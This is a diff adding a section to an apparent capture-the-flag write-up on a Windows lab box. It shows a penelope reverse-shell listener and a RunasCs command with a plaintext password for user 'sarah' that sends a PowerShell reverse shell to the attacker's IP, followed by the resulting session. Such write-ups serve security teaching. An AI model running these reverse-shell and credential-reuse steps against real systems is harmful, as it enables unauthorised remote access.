@@ -307,5 +307,33 @@ PS C:\Temp>
 Now using the creds i have RCE as `sarah`
 
 ```python
+❯❯❯ penelope -p 1338         
+[+] Listening for reverse shells on 0.0.0.0:1338 -> 127.0.0.1 • 192.168.86.128 • 10.10.14.183
+➤  🏠 Main Menu (m) 💀 Payloads (p) 🔄 Clear (Ctrl-L) 🚫 Quit (q/Ctrl-C)
+```
 
+```python
+PS C:\Temp> .\RunasCs.exe sarah eHZGymcLkQnN7! powershell.exe -r 10.10.14.183:1338
+
+[+] Running in session 0 with process function CreateProcessWithLogonW()
+[+] Using Station\Desktop: Service-0x0-c45f5$\Default
+[+] Async process 'C:\WINDOWS\System32\WindowsPowerShell\v1.0\powershell.exe' with pid 1388 created in background.
+PS C:\Temp>
+```
+
+First ill start another listener, then ill use the built in reverse shell function in runascs to send a shell back to my listener
+
+```python
+❯❯❯ penelope -p 1338         
+[+] Listening for reverse shells on 0.0.0.0:1338 -> 127.0.0.1 • 192.168.86.128 • 10.10.14.183
+➤  🏠 Main Menu (m) 💀 Payloads (p) 🔄 Clear (Ctrl-L) 🚫 Quit (q/Ctrl-C)
+[+] [New Reverse Shell] =>  10.129.2.111 WINDOWS 👤 darktrust\sarah 😍️ Session ID <1>
+[+] Added readline support...
+[+] Interacting with session [1] • Readline • Menu key Ctrl-D ⇐
+[+] Session log: /home/kali/.penelope/sessions/10.129.2.111-WINDOWS/2026_12_14-17_47_25-547.log
+────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────────
+PS C:\WINDOWS\system32> whoami
+whoami
+darktrust\sarah
+PS C:\WINDOWS\system32> 
 ```
